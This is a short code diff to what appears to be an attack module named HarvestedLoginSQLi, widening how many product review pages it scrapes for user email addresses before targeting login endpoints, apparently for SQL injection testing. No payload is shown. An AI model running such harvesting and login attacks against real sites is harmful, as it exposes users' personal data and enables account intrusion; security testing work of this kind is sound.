@@ -283,14 +283,14 @@ class HarvestedLoginSQLi(AttackModule):
         base = _base(ctx.client)
         # Harvest author emails from public review/feedback endpoints.
         emails: list[str] = []
-        for pid in range(1, 13):
+        for pid in range(1, 31):
             r = ctx.client.get(f"{base}/rest/products/{pid}/reviews")
             if r is None:
                 continue
             for m in _EMAIL_RE.finditer(r.text):
                 if m.group(1) not in emails:
                     emails.append(m.group(1))
-            if len(emails) >= 10:
+            if len(emails) >= 25:
                 break
         login_paths = ["/rest/user/login"] + [
             "/" + ep.strip("/") for ep in ctx.endpoints
